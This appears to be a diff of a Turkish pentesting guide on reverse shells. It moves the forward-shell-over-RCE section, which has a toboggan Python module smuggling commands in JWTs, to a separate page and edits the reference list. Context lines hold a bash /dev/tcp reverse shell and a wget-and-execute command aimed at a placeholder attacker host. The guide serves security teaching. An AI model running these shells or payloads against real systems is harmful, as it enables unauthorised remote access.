@@ -55,55 +55,7 @@ echo -e '#!/bin/bash\nbash -i >& /dev/tcp/1<ATTACKER-IP>/<PORT> 0>&1' > /tmp/sh.
 wget http://<IP attacker>/shell.sh -P /tmp; chmod +x /tmp/shell.sh; /tmp/shell.sh
 ```
 
-## <span class="translation-source-anchor" id="forward-shell"></span>İleri Kabuk
-
-RCE kullanılabiliyorsa ancak ters kabuk bir güvenlik duvarı, NAT veya giden trafik filtrelemesi tarafından engelleniyorsa, RCE kanalı üzerinden bir ileri yönlü kabuk yarı etkileşimli bir oturum sağlayabilir.<sup>[[12]](#references)</sup>
-
-Bu amaç için önerilen araç, komut yürütme ilkelini etkileşimli bir oturuma dönüştüren [toboggan](https://github.com/n3rada/toboggan.git)'dır.<sup>[[12]](#references)</sup>
-
-Toboggan'ı kullanmak için hedef sisteminizin RCE bağlamına uygun bir Python modülü oluşturun; modül arayüzü, komut çıktısını döndüren bir `execute(command, timeout)` işlevi bekler.<sup>[[12]](#references)</sup> Örneğin, `nix.py` adlı bir modülün yapısı şöyle olabilir:
-
-```python3
-import jwt
-import httpx
-
-def execute(command: str, timeout: float = None) -> str:
-    # Generate JWT Token embedding the command, using space-to-${IFS} substitution for command execution
-    token = jwt.encode(
-        {"cmd": command.replace(" ", "${IFS}")}, "!rLsQaHs#*&L7%F24zEUnWZ8AeMu7^", algorithm="HS256"
-    )
-
-    response = httpx.get(
-        url="https://vulnerable.io:3200",
-        headers={"Authorization": f"Bearer {token}"},
-        timeout=timeout,
-        # ||BURP||
-        verify=False,
-    )
-
-    # Check if the request was successful
-    response.raise_for_status()
-
-    return response.text
-```
-
-Modülü toboggan'ın güncel komut satırı biçimiyle çalıştırın:<sup>[[12]](#references)</sup>
-
-```shell
-toboggan nix.py
-```
-
-Bu, etkileşimli oturumu başlatır. Yerleşik Burp Suite arka ucu için `toboggan --request burp_request.xml` kullanın; komut sarmalayıcı arka ucu için `toboggan --exec-wrapper '<command_template>'`.<sup>[[12]](#references)</sup> kullanın.
-
-Bir diğer olasılık, `IppSec` ileri kabuk uygulamasıdır [**https://github.com/IppSec/forward-shell**](https://github.com/IppSec/forward-shell).<sup>[[13]](#references)</sup>
-
-Aşağıdaki bölümleri değiştirmeniz gerekir:<sup>[[13]](#references)</sup>
-
-- Güvenlik açığı bulunan ana makinenin URL'si
-- Yükünüzün öneki ve son eki (varsa)
-- Yükün gönderilme şekli (üstbilgiler? veriler? ek bilgiler?)
-
-Ardından **komutlar gönderebilir** veya tam bir PTY elde etmek için **`upgrade` komutunu** kullanabilirsiniz; uygulama çıktıyı yaklaşık 1,3 saniyelik aralıklarla yoklar.<sup>[[13]](#references)</sup>
+Mevcut bir RCE kanalı çalışıyor ancak güvenlik duvarı, NAT veya giden trafik filtrelemesi nedeniyle geri bağlantı kabuğu engelleniyorsa bunun yerine [RCE kanalı üzerinden yönlendirme kabukları](../forward-shells-over-rce.md) kullanın.
 
 ## Netcat
 
@@ -495,8 +447,6 @@ Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new
 - [9] [explainshell.com](https://explainshell.com/)
 - [10] [Bash Başvuru Kılavuzu: Yönlendirmeler](https://www.gnu.org/s/bash/manual/html_node/Redirections.html)
 - [11] [Bash Başvuru Kılavuzu: Bash'i Çağırma](https://www.gnu.org/software/bash/manual/html_node/Invoking-Bash.html)
-- [12] [toboggan](https://github.com/n3rada/toboggan)
-- [13] [forward-shell](https://github.com/IppSec/forward-shell)
 - [14] [Global Socket dağıtım talimatları](https://www.gsocket.io/deploy/)
 - [15] [openssl-req](https://docs.openssl.org/4.0/man1/openssl-req/)
 - [16] [openssl-s_server](https://docs.openssl.org/master/man1/openssl-s_server/)
@@ -507,6 +457,6 @@ Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new
 - [21] [Ncat Komut Yürütme](https://nmap.org/ncat/guide/ncat-exec.html)
 - [22] [RFC 9110: CONNECT](https://www.rfc-editor.org/rfc/rfc9110.html#section-9.3.6)
 - [23] [Ncat Başvuru Kılavuzu](https://nmap.org/book/ncat-man.html)
-- [24] [wstunnel README](https://github.com/erebe/wstunnel/blob/main/README.md)
+- [24] [wstunnel README dosyası](https://github.com/erebe/wstunnel/blob/main/README.md)
 
 {{#include ../../banners/hacktricks-training.md}}
